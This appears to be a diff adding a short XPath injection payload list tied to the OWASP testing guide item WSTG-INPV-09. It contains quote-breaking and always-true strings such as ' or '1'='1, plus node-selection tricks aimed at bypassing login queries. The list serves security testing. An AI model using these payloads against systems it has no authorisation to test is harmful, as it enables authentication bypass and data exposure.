@@ -1,0 +1,15 @@
+# XPath Injection Payloads - WSTG-INPV-09
+'
+''
+' or '1'='1
+' or '1'='1' or ''='
+' or 1=1 or ''='
+" or "1"="1
+" or "1"="1" or ""="
+' or count(parent::*[position()=1])=0 or '1'='2
+' or count(parent::*[position()=1])>0 or '1'='2
+1 or 1=1
+admin'] | //user[name='admin
+admin' or 1=1 or 'a'='a
+' or name()='username
+' or //user[name='admin' and password='anything' or '1'='1
